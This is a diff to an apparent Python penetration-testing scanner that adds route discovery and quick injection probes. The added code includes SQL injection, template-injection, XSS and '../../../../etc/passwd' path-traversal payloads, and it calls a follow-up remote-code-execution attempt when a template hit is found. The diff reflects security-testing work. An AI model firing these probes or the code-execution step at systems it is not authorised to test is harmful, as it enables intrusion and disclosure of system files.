@@ -1162,42 +1162,163 @@ def test_host_header_oob(url: str, session: requests.Session, oob):
 # Main runner
 # ─────────────────────────────────────────────────────────
 
+ROUTE_LIMIT = 15
+ROUTE_PARAM_LIMIT = 5
+UNSAFE_ROUTE = re.compile(
+    r"(logout|signout|delete|remove|destroy|reset|revoke|unsubscribe|"
+    r"deactivate|checkout|pay|payment|transfer|withdraw|refund|"
+    r"change-password|reset-password|password-reset|verify|activate|"
+    r"chat|stream|events|sse|socket|poll|notification|subscribe|feed|listen)",
+    re.I)
+
+
+def _route_urls(base: str, routes) -> List[str]:
+    """Turn discovered route records into read-only GET URLs.
+
+    Only GET is exercised here: discovered POST/PUT/PATCH/DELETE routes are
+    not safe to probe without an explicit state-change opt-in. Placeholder
+    path segments are replaced with "1"; query parameters are seeded with a
+    benign value so discover_params() can exercise them.
+    """
+    parameterized, seen = [], set()
+    for route in routes or []:
+        if isinstance(route, str):
+            method, path, params = "GET", route, []
+        else:
+            method = str(route.get("method") or "GET").upper()
+            path = route.get("path") or route.get("url") or ""
+            params = route.get("params") or []
+        if method != "GET" or not path:
+            continue
+        if UNSAFE_ROUTE.search(path):
+            continue
+        path = re.sub(r"\{[^}]+\}", "1", path)
+        path = re.sub(r":[A-Za-z_][A-Za-z0-9_]*", "1", path)
+        url = path if path.startswith(("http://", "https://")) else urljoin(base, path)
+        if "?" not in url and params:
+            query = {str(p): "test" for p in params[:10]
+                     if p and not str(p).startswith("{")}
+            if query:
+                url += "?" + urlencode(query)
+        if url in seen or url.rstrip("/") == (base or "").rstrip("/"):
+            continue
+        seen.add(url)
+        if "?" in url or params:
+            parameterized.append(url)
+    return parameterized[:ROUTE_LIMIT]
+
+
+def _test_url(url: str, session, oob, oob_domain, test_xxe_upload: bool):
+    ok, reason = probe_reachable(session, url)
+    if not ok:
+        unreachable_report(__name__, url, reason)
+        return
+
+    print(f"\n\033[1;35m[*] Injection → {url}\033[0m")
+    params = discover_params(url, session)
+    print(f"   Discovered {len(params)} parameters")
+
+    test_xss(url, session, params)
+    test_sqli(url, session, params)
+    test_sqli_entrypoints(url, session)
+    test_xxe(url, session, oob=oob)
+    test_ssti(url, session, params)
+    test_ssti_body(url, session)
+    test_path_traversal(url, session, params)
+    test_php_wrappers(url, session, params, oob=oob,
+                      oob_domain=oob_domain)
+    test_crlf(url, session)
+    test_open_redirect(url, session, oob=oob)
+    test_host_header_injection(url, session, oob_domain)
+    if oob is not None:
+        test_host_header_oob(url, session, oob)
+
+    if test_xxe_upload:
+        for upload_path in ["/upload", "/api/upload", "/files/upload", "/avatar"]:
+            test_xxe_svg_upload(urljoin(url, upload_path), session, oob=oob)
+
+
+ROUTE_PROBES = [
+    ("'--", "sqli"),
+    ("{{7331*7}}", "ssti"),
+    ("<script>alert(1)</script>", "xss"),
+    ("../../../../etc/passwd", "lfi"),
+]
+
+
+def _test_route(url: str, session, oob, oob_domain):
+    """Bounded triage on a discovered route: four high-signal probes/param."""
+    print(f"\n\033[1;35m[*] Injection route → {url}\033[0m")
+    ok, reason = probe_reachable(session, url)
+    if not ok:
+        return
+
+    params = [p for p in discover_params(url, session)
+              if p.get("type") == "get"][:ROUTE_PARAM_LIMIT]
+    if not params:
+        return
+    print(f"   Discovered {len(params)} route parameters")
+    try:
+        baseline = session.get(url, verify=False, timeout=8).text or ""
+    except Exception:  # noqa: BLE001
+        baseline = ""
+
+    for param in params:
+        hit = False
+        for payload, kind in ROUTE_PROBES:
+            if hit:
+                break
+            try:
+                probe_url = _with_param(url, param["name"], payload)
+                r = session.get(probe_url, verify=False, timeout=8)
+                text = r.text or ""
+            except Exception:  # noqa: BLE001
+                continue
+
+            if kind == "sqli" and any(
+                    re.search(pat, text, re.IGNORECASE)
+                    for pat in SQLI_ERROR_PATTERNS):
+                finding("CRITICAL",
+                        f"SQL Injection (error-based): {param['name']}",
+                        probe_url, payload, text[:300])
+                hit = True
+            elif kind == "ssti" and "51317" in text and "51317" not in baseline:
+                engine = _ssti_refine_engine(url, session, param, "Jinja2/Twig")
+                finding("CRITICAL", f"SSTI ({engine}): {param['name']}",
+                        probe_url, payload,
+                        f"Response contained '51317' — template evaluated")
+                _ssti_try_rce(url, session, param, engine)
+                hit = True
+            elif kind == "xss" and payload in text and payload not in baseline:
+                finding("HIGH", f"Reflected XSS: {param['name']}",
+                        probe_url, payload, text[:300])
+                hit = True
+            elif kind == "lfi" and PASSWD_RE.search(text) \
+                    and not PASSWD_RE.search(baseline):
+                finding("CRITICAL", f"Path Traversal/LFI: {param['name']}",
+                        probe_url, payload, text[:300])
+                hit = True
+
+
 def run(targets: List[str], auth_token: str = None, oob_domain: str = None,
-        test_xxe_upload: bool = True, oob=None):
+        test_xxe_upload: bool = True, oob=None, routes=None):
     session = requests.Session()
     session.headers.update({"User-Agent": "Mozilla/5.0 (Pentest; RedTeam/1.0)"})
     if auth_token:
         session.headers["Authorization"] = f"Bearer {auth_token}"
 
     for target in targets:
-        ok, reason = probe_reachable(session, target)
-        if not ok:
-            unreachable_report(__name__, target, reason)
+        _test_url(target, session, oob, oob_domain, test_xxe_upload)
+
+    route_urls = []
+    for target in targets:
+        route_urls.extend(_route_urls(target, routes))
+    seen = set(targets)
+    for url in route_urls:
+        if url in seen:
             continue
-
-        print(f"\n\033[1;35m[*] Injection → {target}\033[0m")
-        params = discover_params(target, session)
-        print(f"   Discovered {len(params)} parameters")
-
-        test_xss(target, session, params)
-        test_sqli(target, session, params)
-        test_sqli_entrypoints(target, session)
-        test_xxe(target, session, oob=oob)
-        test_ssti(target, session, params)
-        test_ssti_body(target, session)
-        test_path_traversal(target, session, params)
-        test_php_wrappers(target, session, params, oob=oob,
-                          oob_domain=oob_domain)
-        test_crlf(target, session)
-        test_open_redirect(target, session, oob=oob)
-        test_host_header_injection(target, session, oob_domain)
-        if oob is not None:
-            test_host_header_oob(target, session, oob)
-
-        if test_xxe_upload:
-            # Try common upload endpoints for XXE via SVG
-            for upload_path in ["/upload", "/api/upload", "/files/upload", "/avatar"]:
-                test_xxe_svg_upload(urljoin(target, upload_path), session, oob=oob)
+        seen.add(url)
+        _test_route(url, session, oob, oob_domain)
 
     return FINDINGS
 
